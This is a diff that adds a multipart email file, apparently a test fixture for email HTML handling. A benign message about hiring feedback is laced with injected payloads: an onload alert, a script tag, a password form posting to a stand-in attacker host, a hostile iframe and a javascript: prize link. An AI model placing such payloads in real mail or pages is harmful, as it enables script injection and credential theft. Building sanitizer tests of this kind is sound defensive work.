@@ -1,0 +1,43 @@
+From: Ada Okafor <ada@example.com>
+To: Zainab Bello <zainab@example.net>
+Subject: Hiring loop feedback
+Date: Sun, 22 Nov 2026 10:23:00 +0000
+Message-ID: <00175.b025cbaa@mail.example.com>
+MIME-Version: 1.0
+Content-Type: multipart/alternative; boundary="=_ufr_00175_a"
+
+--=_ufr_00175_a
+Content-Type: text/plain; charset="utf-8"
+Content-Transfer-Encoding: base64
+
+SGkgWmFpbmFiLA0KDQpJIGhhZCBhIGxvb2sgdGhpcyBtb3JuaW5nIGFuZCBpdCBtb3N0bHkgd29y
+a3MgZm9yIG1lLiBXZSBzdGlsbCBuZWVkIHNpZ24tb2ZmIGZyb20gZmluYW5jZS4NCg0KVGhhbmtz
+IGZvciBzZW5kaW5nIHRoaXMgb3ZlciBzbyBxdWlja2x5LiBDb3VsZCB5b3UgY2hlY2sgdGhlIG51
+bWJlcnMgaW4gdGhlIHNlY29uZCB0YWJsZT8NCg0KVGhlIGNsaWVudCBsaWtlZCB0aGUgZGlyZWN0
+aW9uIGFuZCBhc2tlZCBmb3IgbW9yZSBkZXRhaWwuDQoNCkJlc3QsDQpBZGEgT2thZm9y
+
+--=_ufr_00175_a
+Content-Type: text/html; charset="utf-8"
+Content-Transfer-Encoding: quoted-printable
+
+<!DOCTYPE html>
+<html><head><meta charset=3D"utf-8"></head>
+<body onload=3D"alert(1)" style=3D"font-family: Arial, sans-serif; font-siz=
+e: 14px; color: #222">
+<p>Hi Zainab,</p>
+<p>I <b>had</b> a look this morning and it mostly works for me. We still ne=
+ed sign-off from finance.</p>
+<p>Thanks for sending this over so quickly. Could you check the numbers in =
+the second table?</p>
+<p>The client liked the direction and asked for more detail.</p>
+<p>Best,<br>
+Ada Okafor</p>
+<p><a href=3D"https://www.example.org/docs/7461">Open in the portal</a></p>
+<script>document.title=3D"pwned"</script>
+<form action=3D"https://evil.example.net/steal"><input name=3D"pw"></form>
+<iframe src=3D"https://evil.example.net/frame" width=3D"300" height=3D"80">=
+</iframe>
+<p><a href=3D"javascript:alert(2)">Claim your prize</a></p>
+</body></html>
+
+--=_ufr_00175_a--
